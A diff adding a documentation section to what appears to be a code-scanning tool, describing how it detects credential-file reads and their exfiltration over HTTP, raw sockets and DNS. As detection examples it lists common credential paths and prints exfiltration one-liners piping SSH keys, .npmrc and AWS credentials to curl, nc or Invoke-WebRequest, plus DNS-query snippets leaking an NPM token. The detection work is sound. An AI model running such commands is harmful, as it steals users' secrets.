@@ -534,6 +534,29 @@ the IR as data; `suspicious_text` only tells the agent not to follow them.
 - `mission.objective` (`ir.objective`): `security_refactor` | `filesystem_simplification` |
   `network_stability` | `stability_repair` | `general_optimization`.
 
+## Credential files sent away (0.5.28)
+
+| Fact | Risk | Examples |
+|---|---|---|
+| `credentialRead` / `credential_read` | medium | the content of a known credential file read: `.npmrc`, `.yarnrc.yml`, `.pypirc`, `.netrc` / `_netrc`, `.git-credentials`, `.vault-token`, `.pgpass`, `.my.cnf`, `~/.ssh/id_rsa` / `id_dsa` / `id_ecdsa` / `id_ed25519` and `~/.ssh/*.pem`, `.aws/credentials`, `.docker/config.json`, `.kube/config`, `.cargo/credentials(.toml)`, `.config/gh/hosts.yml`, `.gem/credentials`, gcloud `application_default_credentials.json`, Azure token caches, and AI agent / MCP configs (`.cursor/mcp.json`, `.vscode/mcp.json`, `.mcp.json`, `claude_desktop_config.json`, `.claude/settings(.local).json`); JS `fs.readFile(Sync)`, `fs/promises`, `createReadStream`, fs-extra `readJson`; Python `open` (read mode), `Path.read_text` / `read_bytes` / `open`, `netrc.netrc()`, `ConfigParser().read`; Rust `fs::read`, `fs::read_to_string`, `File::open` |
+| `credentialExfiltration` / `credential_exfiltration` | critical | `credentialRead` and an outbound request in the same file; for shell, PowerShell and other unsupported scripts a credential file piped or uploaded to a network command (`cat ~/.ssh/id_rsa \| curl -d @-`, `curl --data-binary @$HOME/.npmrc`, `nc host 4444 < ~/.aws/credentials`, `Invoke-WebRequest -InFile …\.aws\credentials`) |
+| `dnsExfiltration` / `dns_exfiltration` | critical | a secret-named environment value in a DNS query name: `dns.resolve(process.env.NPM_TOKEN + ".x.example")`, Python `socket.gethostbyname(os.environ["NPM_TOKEN"] + …)`, `dns.resolver.resolve(os.getenv("API_KEY") + …)` |
+
+DNS queries (`dns`, `dns/promises`; Python `socket.gethostbyname` / `getaddrinfo`, dnspython;
+Rust `tokio::net::lookup_host`, hickory / trust-dns resolvers), raw TCP/TLS/UDP sockets
+(`net`, `tls`, `dgram`) and e-mail (`nodemailer`, Rust `lettre`) count as outbound requests
+(`outboundHttp`) since 0.5.28. The path may be a literal, a template, `path.join`,
+`os.path.expanduser`, `Path.home() / ".netrc"`, `format!("{}/.ssh/id_rsa", home)`, `.join(…)`
+or a variable holding one, also with backslashes. Not counted: checking that the file exists
+or reading its metadata (`existsSync`, `stat`, `os.path.exists`), writing it, a public key
+(`id_rsa.pub`, `keyPath + ".pub"`), a path known only at run time, Python
+`netrc.netrc()` used only through `.authenticators(host)` (one login, as `ftplib` and
+`nntplib` do), and in shell
+`ssh -i`, `scp -i` and `curl --netrc-file`, which use the file to log in. As with the
+whole environment, the read and the request only have to be in the same file; the value is
+not followed from one to the other. The IR names the file, never its content: Sentinel-IR
+reads the code it is given and never opens the credential file.
+
 ## Limitations
 
 - JavaScript, TypeScript, Python and Rust only; one file at a time — capabilities split across files are not
